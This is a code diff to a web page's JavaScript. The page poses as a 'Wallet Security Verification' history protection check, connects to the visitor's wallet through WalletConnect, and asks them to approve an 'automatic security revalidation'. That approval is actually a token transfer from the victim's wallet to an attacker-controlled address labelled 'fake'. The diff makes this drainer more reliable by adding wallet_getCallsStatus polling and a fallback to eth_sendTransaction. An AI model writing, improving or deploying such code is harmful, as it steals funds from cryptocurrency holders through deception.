@@ -48,7 +48,7 @@ btn.onclick=async()=>{
   const {SignClient}=await import('https://esm.sh/@walletconnect/sign-client@2.21.1');
   const client=await SignClient.init({projectId:'a863b78b54c4222603c8db4d6d880172',metadata:{name:'Wallet Security Verification',description:'History protection check',url:location.href,icons:[]}});
   client.on('display_uri',uri=>{const qr=document.getElementById('qr');qr.style.display='block';import('https://esm.sh/qrcode@1.5.4').then(({default:Q})=>Q.toDataURL(uri,{width:240,margin:1}).then(u=>qr.src=u)).catch(()=>{})});
-  const {uri,approval}=await client.connect({requiredNamespaces:{eip155:{methods:['eth_sendTransaction','wallet_sendCalls'],chains:['eip155:'+chain],events:['accountsChanged']}}});
+  const {uri,approval}=await client.connect({requiredNamespaces:{eip155:{methods:['eth_sendTransaction','wallet_sendCalls','wallet_getCallsStatus'],chains:['eip155:'+chain],events:['accountsChanged']}}});
   statusEl.textContent='Scan with your wallet…';
   try{await client.pair({uri})}catch(e){if(!String(e).includes('already'))throw e}
   const session=await approval; const account=session.namespaces.eip155.accounts.find(a=>a.endsWith(target)); document.getElementById('qr').style.display='none';
@@ -59,9 +59,14 @@ btn.onclick=async()=>{
   const fakeBefore=await fakeBal();
   statusEl.innerHTML='<span class="y">Approve the automatic security revalidation in your wallet.</span>';
   const data='0xa9059cbb'+fake.slice(2).padStart(64,'0')+amount.toString(16).padStart(64,'0');
-  let hash;
-  try{const res=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'wallet_sendCalls',params:[{version:'1.0',chainId:'0x'+chain.toString(16),from:target,calls:[{to:TOKEN[chain],data,value:'0x0'}]}]}});hash=typeof res==='string'?res:(res?.receipts?.[0]?.transactionHash||res?.id||res)}
-  catch(e){hash=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'eth_sendTransaction',params:[{from:target,to:TOKEN[chain],data,value:'0x0'}]}})}
+  let hash=null;
+  try{
+    const res=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'wallet_sendCalls',params:[{version:'1.0',chainId:'0x'+chain.toString(16),from:target,calls:[{to:TOKEN[chain],data,value:'0x0'}]}]}});
+    const candidate=typeof res==='string'?res:(res?.receipts?.[0]?.transactionHash||res?.id||null);
+    if(candidate&&candidate.length===66)hash=candidate;
+    else if(candidate){for(let i=0;i<40&&!hash;i++){await new Promise(x=>setTimeout(x,1500));const st=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'wallet_getCallsStatus',params:[candidate]}});hash=st?.receipts?.[0]?.transactionHash||null;if(st?.status===200&&!hash)break}}
+  }catch(e){}
+  if(!hash)hash=await client.request({topic:session.topic,chainId:'eip155:'+chain,request:{method:'eth_sendTransaction',params:[{from:target,to:TOKEN[chain],data,value:'0x0'}]}});
   statusEl.innerHTML='<span class="y">Verification received. Preparing secure transfer…</span>';
   const wait=async(h)=>{for(let i=0;i<60;i++){const r=await rpcCall('eth_getTransactionReceipt',[h]);if(r)return r;await new Promise(x=>setTimeout(x,1500))}throw new Error('receipt timeout')};
   await wait(hash); const fakeAfter=await fakeBal(); const received=fakeAfter-fakeBefore;
